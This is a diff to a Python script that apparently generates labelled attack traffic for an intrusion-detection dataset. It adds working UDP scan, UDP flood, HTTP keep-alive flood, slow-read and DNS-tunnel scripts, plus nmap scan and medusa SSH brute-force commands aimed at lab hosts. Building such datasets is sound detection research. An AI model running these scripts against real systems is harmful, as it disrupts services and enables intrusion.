@@ -46,6 +46,10 @@ ATTACKS = {
     "nc_scan": ("PORTSCAN", True), "nmap_fin": ("PORTSCAN", True), "nping_udp_flood": ("DOS", True),
     "curl_http_flood": ("DOS", True), "py_slow_post": ("DOS", True), "paramiko_bruteforce": ("BRUTEFORCE", True),
     "dns_tunnel_b64": ("DNS_TUNNEL", True),
+    # round 4: never recorded before its test sessions
+    "nmap_xmas": ("PORTSCAN", True), "nmap_ack": ("PORTSCAN", True), "py_udp_scan": ("PORTSCAN", True),
+    "py_udp_spray": ("DOS", True), "http_keepalive_flood": ("DOS", True), "py_slow_read": ("DOS", True),
+    "medusa_ssh": ("BRUTEFORCE", True), "dns_tunnel_txt": ("DNS_TUNNEL", True),
 }
 
 
@@ -458,6 +462,75 @@ for i in range(int(n)):
     time.sleep(random.random() * 0.15)
 """
 
+UDP_SCAN = """
+import random, socket, sys, time
+ip, dst, n = sys.argv[1:]
+for port in random.sample(range(1, 30000), int(n)):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(0.12); s.bind((ip, 0))
+    try: s.sendto(b'', (dst, port)); s.recv(512)
+    except OSError: pass
+    s.close(); time.sleep(random.random() * 0.05)
+"""
+UDP_SPRAY = """
+import os, random, socket, sys, time
+ip, dst, n, rate = sys.argv[1:]; n, gap = int(n), 1 / float(rate)
+socks = []
+for _ in range(8):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.bind((ip, 0)); socks.append(s)
+for i in range(n):                       # random ports and sizes from a few source ports
+    try: random.choice(socks).sendto(os.urandom(random.randint(16, 1000)), (dst, random.randint(1024, 65000)))
+    except OSError: pass
+    time.sleep(gap)
+"""
+KEEPALIVE_FLOOD = """
+import socket, sys, threading
+ip, dst, conns, per = sys.argv[1:]
+def worker():
+    try:
+        s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(5); s.bind((ip, 0)); s.connect((dst, 80))
+        req = b'GET /s HTTP/1.1\\r\\nHost: lab\\r\\nConnection: keep-alive\\r\\n\\r\\n'
+        for _ in range(int(per) // 10):              # pipelined, ten at a time
+            s.sendall(req * 10); got = 0
+            while got < 10:
+                d = s.recv(65536)
+                if not d: return
+                got += d.count(b'HTTP/1.1 ')
+        s.close()
+    except OSError: pass
+ts = [threading.Thread(target=worker) for _ in range(int(conns))]
+[t.start() for t in ts]; [t.join(30) for t in ts]
+"""
+SLOW_READ = """
+import socket, sys, time
+ip, dst, n = sys.argv[1:]; held = []
+for _ in range(int(n)):
+    try:
+        s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, 1024)
+        s.settimeout(2); s.bind((ip, 0)); s.connect((dst, 80)); s.sendall(b'GET /x HTTP/1.1\\r\\nHost: lab\\r\\n\\r\\n'); held.append(s)
+    except OSError: pass
+end = time.time() + 16
+while time.time() < end:
+    time.sleep(1)
+    for s in held:
+        try: s.recv(32)
+        except OSError: pass
+"""
+TUNNEL_TXT = """
+import os, random, socket, struct, sys, time
+ip, dst, n = sys.argv[1:]
+digits = '0123456789abcdefghijklmnopqrstuvwxyz'
+s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(0.5); s.bind((ip, 0))
+for i in range(int(n)):                  # one source port for the whole tunnel
+    v = int.from_bytes(os.urandom(random.randint(18, 30)), 'big'); data = ''
+    while v: v, r = divmod(v, 36); data = digits[r] + data
+    labels = [data[j:j + 40] for j in range(0, len(data), 40)] + ['%x' % i, 'tunnel', 'example']
+    q = os.urandom(2) + b'\\x01\\x00\\x00\\x01' + b'\\0' * 6
+    q += b''.join(bytes([len(x)]) + x.encode() for x in labels) + b'\\0' + struct.pack('>HH', 16, 1)
+    try: s.sendto(q, (dst, 53)); s.recv(2048)
+    except OSError: pass
+    time.sleep(0.02 + random.random() * 0.12)
+"""
+
 
 def attack(name, ip, rng):
     v6 = ":" in ip
@@ -500,19 +573,27 @@ def attack(name, ip, rng):
         "py_slow_post": ["python", "-c", SLOW_POST, ip, dst, str(n(60, 200))],
         "paramiko_bruteforce": ["python", "-c", PARAMIKO, ip, dst, str(n(15, 35))],
         "dns_tunnel_b64": ["python", "-c", TUNNEL64, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(80, 160))],
+        "nmap_xmas": [*nm, "-sX", "-T4", "-p", f"1-{n(80, 400)}", "--host-timeout", "25s", dst],
+        "nmap_ack": [*nm, "-sA", "-T4", "-p", f"1-{n(100, 500)}", "--host-timeout", "25s", dst],
+        "py_udp_scan": ["python", "-c", UDP_SCAN, ip, dst, str(n(60, 160))],
+        "py_udp_spray": ["python", "-c", UDP_SPRAY, ip, dst, str(n(1500, 4000)), str(n(200, 600))],
+        "http_keepalive_flood": ["python", "-c", KEEPALIVE_FLOOD, ip, dst, str(n(4, 12)), str(n(300, 1000))],
+        "py_slow_read": ["python", "-c", SLOW_READ, ip, dst, str(n(40, 150))],
+        "medusa_ssh": ["medusa", "-h", dst, "-u", "labuser", "-P", words, "-M", "ssh", "-t", str(n(2, 5)), "-f"],
+        "dns_tunnel_txt": ["python", "-c", TUNNEL_TXT, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(80, 180))],
     }
     return dst, cmds[name]
 
 
 # Tools that cannot choose a source address, or have no IPv6 support
-IPV4_ONLY = {"hping_syn_flood", "hping_udp_flood", "nping_syn_flood", "nping_udp_flood"}
-PRIMARY_SOURCE = {"nmap_connect", "hydra_ssh"}
+IPV4_ONLY = {"hping_syn_flood", "hping_udp_flood", "nping_syn_flood", "nping_udp_flood", "medusa_ssh"}
+PRIMARY_SOURCE = {"nmap_connect", "hydra_ssh", "medusa_ssh"}
 
 
 def main():
     sid, split, seed, seconds = sys.argv[1], sys.argv[2], int(sys.argv[3]), int(sys.argv[4])
     chosen = sys.argv[5].split(",")
-    if sid.startswith("r3"):            # round 3 also has normal activity that was not used before
+    if sid.startswith(("r3", "r4")):    # rounds 3 and 4 also have normal activity that was not used before
         User.MIX = (*User.MIX, ("longpoll", 2), ("ssh_jobs", 2))
     for a in chosen:
         if ATTACKS[a][1] and split != "test":
